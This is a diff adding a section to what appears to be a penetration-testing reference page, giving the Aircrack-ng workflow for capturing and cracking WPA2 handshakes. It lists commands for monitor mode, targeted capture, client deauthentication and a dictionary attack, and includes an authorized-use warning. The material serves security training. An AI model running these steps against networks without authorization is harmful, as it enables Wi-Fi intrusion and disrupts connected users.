@@ -1,0 +1,23 @@
+<section class="tool-section" id="aircrack" data-category="Wireless">
+  <div class="section-header">
+    <div class="section-icon">📡</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Wireless</div>
+      <h1 class="section-title">Aircrack-ng Suite</h1>
+      <div class="section-desc">Complete suite for wireless network security assessment: monitoring, capturing handshakes, and cracking WPA/WEP keys.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-pnpt">PNPT</span></div>
+    </div>
+  </div>
+  <div class="alert alert-warn"><span class="alert-icon">⚠️</span><span>Wireless testing requires a compatible wireless adapter that supports monitor mode. Use only on authorized networks.</span></div>
+  <div class="subsection"><div class="subsection-title">WPA2 Handshake Capture Workflow</div>
+    <div class="table-wrap" style="padding:16px">
+      <div class="workflow">
+        <div class="wf-step"><div class="wf-num">1</div><div class="wf-content"><div class="wf-title">Enable monitor mode</div><code class="wf-code">sudo airmon-ng start wlan0</code><div class="wf-desc">Creates wlan0mon interface. Kill interfering processes first: <code>sudo airmon-ng check kill</code>.</div></div></div>
+        <div class="wf-step"><div class="wf-num">2</div><div class="wf-content"><div class="wf-title">Discover networks</div><code class="wf-code">sudo airodump-ng wlan0mon</code><div class="wf-desc">List all visible access points. Note target BSSID and channel.</div></div></div>
+        <div class="wf-step"><div class="wf-num">3</div><div class="wf-content"><div class="wf-title">Capture on target AP</div><code class="wf-code">sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon</code><div class="wf-desc">Lock to channel 6, target BSSID, save to capture.cap. Wait for client connection or deauth one.</div></div></div>
+        <div class="wf-step"><div class="wf-num">4</div><div class="wf-content"><div class="wf-title">Deauth client to force reconnect</div><code class="wf-code">sudo aireplay-ng -0 10 -a AA:BB:CC:DD:EE:FF -c CLIENT_MAC wlan0mon</code><div class="wf-desc">Send 10 deauth frames to client. Forces reconnect which captures handshake. Watch airodump for "WPA handshake:" in top-right.</div></div></div>
+        <div class="wf-step"><div class="wf-num">5</div><div class="wf-content"><div class="wf-title">Crack the handshake</div><code class="wf-code">aircrack-ng -w /usr/share/wordlists/rockyou.txt -b AA:BB:CC:DD:EE:FF capture.cap</code><div class="wf-desc">Dictionary attack against WPA2 handshake. Or convert to hashcat 22000 format: <code>hcxpcapngtool -o hash.hc22000 capture.cap</code>.</div></div></div>
+      </div>
+    </div>
+  </div>
+</section>
